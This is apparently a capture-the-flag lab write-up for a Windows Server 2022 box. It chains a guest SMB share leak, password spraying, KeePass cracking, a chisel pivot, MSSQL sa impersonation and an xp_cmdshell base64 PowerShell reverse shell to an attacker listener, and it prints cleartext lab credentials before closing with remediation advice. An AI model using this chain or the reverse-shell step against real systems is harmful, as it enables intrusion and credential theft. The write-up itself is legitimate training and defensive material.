@@ -1,0 +1,284 @@
+#+TITLE: MegaCorp (WIN-0MTGMLVOBBO)
+#+AUTHOR: <your name / handle>
+#+DATE: 2026-05-23
+#+OPTIONS: toc:2 num:t ^:nil
+#+STARTUP: showall
+#+PROPERTY: header-args :exports code
+
+* TL;DR
+A standalone Windows Server 2022 that never needed a single exploit to fall.
+A guest-readable HR share leaked a temporary onboarding password; a spray
+turned it into a foothold, and a KeePass database sitting in an IT share —
+cracked offline — handed me a WinRM user. That user couldn't do much on the
+box itself, but it could reach a Microsoft SQL Server bound to localhost. I
+pivoted into it with chisel, and inside the database engine found the real
+flaw: my login was allowed to impersonate =sa=. From =sa= to =xp_cmdshell=
+is one step, and =xp_cmdshell= runs as the service account — privileged
+enough to read the flag outright.
+
+The interesting part isn't any one trick. It's that the box is a chain of
+small trust mistakes — a shared password, a looted vault, an over-permissive
+SQL grant — each one bridging to the next.
+
+* The chain
+#+begin_example
+guest  (SMB, no creds)
+   │  readable "HR" share → employees.eml
+   ▼
+temp password "MegaCorp2026!"  → spray
+   │
+   ▼
+tim.torner  (still on the default; read access to "IT" share → KeePass db)
+   │  keepass2john + john → master key
+   ▼
+fred.green  (KeePass entry; Remote Management Users → WinRM)
+   │  chisel reverse SOCKS → internal MSSQL :1433
+   ▼
+MSSQL login  (IMPERSONATE on the sa login)
+   │  EXECUTE AS sa → xp_cmdshell (runs as the service account)
+   ▼
+sysadmin service account → flag read
+#+end_example
+
+* Scope
+- Standalone Windows Server 2022, not domain-joined.
+- Entry services: SMB (445) and WinRM (5985). The decisive service — MSSQL
+  on 1433 — is bound internally and only shows up once you're on the box.
+
+* Recon
+#+begin_src sh
+nmap -p- --min-rate 1000 -T4 $ip -on nmap
+#+end_src
+
+#+begin_example
+135/tcp   open  msrpc
+139/tcp   open  netbios-ssn
+445/tcp   open  microsoft-ds   # SMB
+5985/tcp  open  wsman          # WinRM
+49667/tcp open  unknown
+49669/tcp open  unknown
+#+end_example
+
+Two ways in: *445 (SMB)* and *5985 (WinRM)*. WinRM says it upfront — valid
+creds for anyone in =Remote Management Users= buys a clean remote shell. No
+1433 here: the SQL server that ends up mattering isn't reachable from
+outside. I flagged that gap for later and started with SMB.
+
+* Foothold
+#+begin_src sh
+nxc smb 192.168.186.132 -u guest -p '' --shares
+nxc smb 192.168.186.132 -u guest -p '' --rid-brute
+#+end_src
+
+A non-default readable share: =HR=. The RID brute also hands me usernames —
+=jose.castillo=, =tim.torner=, =fred.green=, =sysadmin=. I pull everything
+out of =HR=:
+
+#+begin_src sh
+smbclient.py guest@$ip -no-pass
+# use HR → mget *   (employees.eml, New_Employees.pdf, ...)
+#+end_src
+
+=New_Employees.pdf= lists the new hires; =employees.eml= leaks what HR
+should never have written down — the temporary password every new account
+got:
+
+#+begin_example
+temporary password is <snip>
+They will have to change the password once they login.
+#+end_example
+
+* tim.torner — spray the default
+=jose.castillo= and =tim.torner= show up in both the RID brute and the
+onboarding PDF, so they're the obvious spray targets.
+
+#+begin_src sh
+nxc smb 192.168.186.132 -u jose.castillo -p <snip>  --shares
+nxc smb 192.168.186.132 -u tim.torner   -p <snip> shares
+#+end_src
+
+Both never changed the default. The difference is permissions: =tim.torner=
+can read the =IT= share, and =IT= holds a KeePass database.
+
+#+begin_src sh
+smbclient.py tim.torner: <snip>192.168.186.132
+# use IT → get Database.kdb
+#+end_src
+
+* fred.green — loot the vault
+#+begin_src sh
+file Database.kdb
+# Keepass password database 1.x KDB, 6 groups, 6 entries,
+#   600000 key transformation rounds
+#+end_src
+
+#+begin_note
+A KeePass file is encrypted with a master key derived from a passphrase; it
+stores encrypted entries, not cleartext. =keepass2john= pulls out a "hash"
+of that master key that John can attack *offline* — no network noise, no
+account lockout. The 600000 KDF rounds are a deliberate work factor to slow
+each guess, but they don't save a weak passphrase.
+#+end_note
+
+#+begin_src sh
+keepass2john Database.kdb > hash
+john hash --wordlist=/usr/share/wordlists/rockyou.txt
+# → princess
+#+end_src
+
+Open the db with KeePassXC (master password =princess=):
+
+| # | Title      | Username    | Password             |
+|---+------------+-------------+----------------------|
+| 1 | Fred Green |             | 7ERRI9Q0YEfvJYF      |
+| 2 |            | testaccount | noodlebooger90000    |
+| 3 |            | legacyadmin | hrCrazh5zKagLPQiD6wM |
+
+=Fred Green= maps to =fred.green= from the RID brute. Test it:
+
+#+begin_src sh
+nxc winrm 192.168.186.132 -u fred.green -p '7ERRI9Q0YEfvJYF'   # (Pwn3d!)
+#+end_src
+
+=(Pwn3d!)= — =fred.green= is in =Remote Management Users=, so WinRM is open.
+
+#+begin_src sh
+evil-winrm -i 192.168.186.132 -u fred.green -p '7ERRI9Q0YEfvJYF'
+#+end_src
+
+=whoami /all= on this user is unremarkable (=SeChangeNotify=,
+=SeIncreaseWorkingSet=): nothing directly abusable. The lead is elsewhere.
+
+* Internal recon — MSSQL hiding on localhost
+=C:\= has a =SQL2025= folder, and the local listeners confirm it:
+
+#+begin_src powershell
+netstat -ano
+# TCP  0.0.0.0:1433  LISTENING  2280
+#+end_src
+
+Port *1433* is live but *never showed up in the external nmap* — MSSQL is
+only reachable from the box's own network stack. To talk to it from Kali I
+have to pivot through =fred.green='s shell.
+
+* Pivot — chisel reverse SOCKS
+#+begin_note
+The problem: MSSQL answers on the victim's internal interface, and the
+firewall hides it from outside — Kali can't open a direct TCP connection to
+1433. Pivoting uses the already-owned host as a bridge, so connections
+toward the internal service originate /from the victim/.
+
+SOCKS is the mechanism: a layer-5 proxy that just forwards TCP (it doesn't
+parse the app payload), so MSSQL, SMB, anything over TCP passes through.
+chisel builds an encrypted tunnel between Kali and the victim and exposes a
+SOCKS proxy on top. I use *reverse* mode — the victim dials out to me —
+because outbound from the victim is almost always allowed while inbound
+isn't. Finally =proxychains= forces a normal tool's traffic through that
+SOCKS proxy without the tool knowing anything about the tunnel.
+
+: [Kali] ── chisel server (SOCKS :1080) ──┐
+:                                          │  reverse tunnel
+: [Victim] ── chisel client ──────────────┘  (outbound to Kali:80)
+:        └── opens connections to 192.168.186.132:1433
+#+end_note
+
+Upload chisel over the WinRM shell, then wire up the tunnel:
+
+#+begin_src powershell
+cd C:\ProgramData
+upload /home/kali/Downloads/transfers/chisel.exe
+./chisel.exe client 192.168.186.128:80 R:socks
+#+end_src
+
+#+begin_src sh
+# Kali side, reverse server:
+./chisel server -p 80 --reverse &
+# /etc/proxychains4.conf → socks5 127.0.0.1 1080
+proxychains -q impacket-mssqlclient fred.green:'7ERRI9Q0YEfvJYF'@127.0.0.1 -windows-auth
+#+end_src
+
+Inside MSSQL as =WIN-0MTGMLVOBBO\fred.green=.
+
+* MSSQL — abuse #1: impersonate sa
+#+begin_note
+In MSSQL a login can be granted =IMPERSONATE= over another login — a
+legitimate feature for running code in a different security context. But if
+a weak login can impersonate a high-privileged one like =sa= (the built-in
+super-admin), it's a straight escalation *inside the engine*: after
+=EXECUTE AS LOGIN = 'sa'=, every statement runs with =sa='s rights.
+#+end_note
+
+#+begin_src sql
+enum_impersonate
+#+end_src
+
+#+begin_example
+permission_name  state_desc  grantee               grantor
+IMPERSONATE      GRANT       WIN-...\fred.green     sa
+#+end_example
+
+=fred.green= can impersonate =sa=. Switch into it:
+
+#+begin_src sql
+exec_as_login sa
+# prompt → SQL (sa dbo@master)>
+#+end_src
+
+* sysadmin — abuse #2: xp_cmdshell → reverse shell
+As =sa= I enable advanced options and the =xp_cmdshell= stored procedure,
+which runs OS commands:
+
+#+begin_src sql
+EXEC sp_configure 'Show Advanced Options', 1; RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
+EXEC master..xp_cmdshell 'whoami';
+#+end_src
+
+#+begin_example
+win-0mtgmlvobbo\sysadmin
+#+end_example
+
+The MSSQL service runs as =sysadmin= — a more privileged account than
+=fred.green=, and every command through =xp_cmdshell= inherits that context.
+Rather than one-shot commands I upgrade to a real interactive shell. I
+generate a PowerShell base64 one-liner (revshells.com, "PowerShell #3
+(Base64)") pointing at =192.168.186.128:445=, start a listener, and fire it
+through =xp_cmdshell=:
+
+#+begin_src sh
+# Kali listener:
+nc -lnvp 445
+#+end_src
+
+#+begin_src sql
+EXEC master..xp_cmdshell 'powershell -e JABzAGw...<base64>...';
+#+end_src
+
+The callback lands as =sysadmin=:
+
+#+begin_src powershell
+whoami
+# win-0mtgmlvobbo\sysadmin
+#+end_src
+
+* Proof — flag
+From the interactive =sysadmin= shell I locate and read the flag
+* Lessons
+- *A shared "temporary" password is a foothold generator.* One leaked
+  default plus users who never rotated it is the whole early chain.
+- *Secrets in shares are loot.* A KeePass db in a readable IT share only
+  matters as much as its master password — and =princess= fell to rockyou
+  instantly.
+- *Impersonation is the real privesc here.* No OS-level exploit was needed:
+  a single over-permissive =IMPERSONATE= grant on =sa= collapsed the gap
+  between a low-priv SQL login and OS command execution.
+
+* Remediation
+- Force a password change at first logon and don't reuse one temporary
+  password across every new account.
+- Don't store password databases or secrets in accessible shares; if you
+  must, use a strong KeePass master key.
+- Revoke =IMPERSONATE= between MSSQL logins — a non-admin login should never
+  be able to impersonate =sa=.
+- Disable =xp_cmdshell= and run the MSSQL service under a least-privilege
+  account.
